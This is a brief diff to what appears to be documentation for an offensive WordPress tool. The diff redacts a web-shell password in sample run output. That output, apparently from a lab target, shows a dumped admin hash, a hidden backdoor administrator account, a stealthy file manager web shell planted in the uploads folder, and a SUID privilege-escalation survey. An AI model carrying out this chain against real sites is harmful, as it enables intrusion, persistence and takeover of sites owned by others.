@@ -37,7 +37,7 @@ Stages, all in one run:
     [USERS]  1 rows; plugins=1 theme=breakdance-zero/breakdance-zero
              id=1 admin admin@lab.local hash=$wp$2y$10$QOMooXO... caps=a:1:{s:13:"administrator";b:1;}
     [ADMIN]  wp_sup_<hex> / <random pw> (uid=2) login OK  (wp-login.php -> 302 /wp-admin/ + wordpress_logged_in cookie)
-    [TFM]    /wp-content/uploads/wp-options-<hex>.php pw=PsSa!Fay-2026xK
+    [TFM]    /wp-content/uploads/wp-options-<hex>.php pw=<redacted>
              md5=4bd3433f2ee589e5a969104981eb2052 (matches master) login=True ex=True stealth404=True
     [PRIVESC] sudo=no-sudo suid=8 (/usr/bin/{gpasswd,umount,chsh,chfn,su,passwd,newgrp,mount})
              candidates=[] kernel=6.6.87.2-microsoft-standard-WSL2
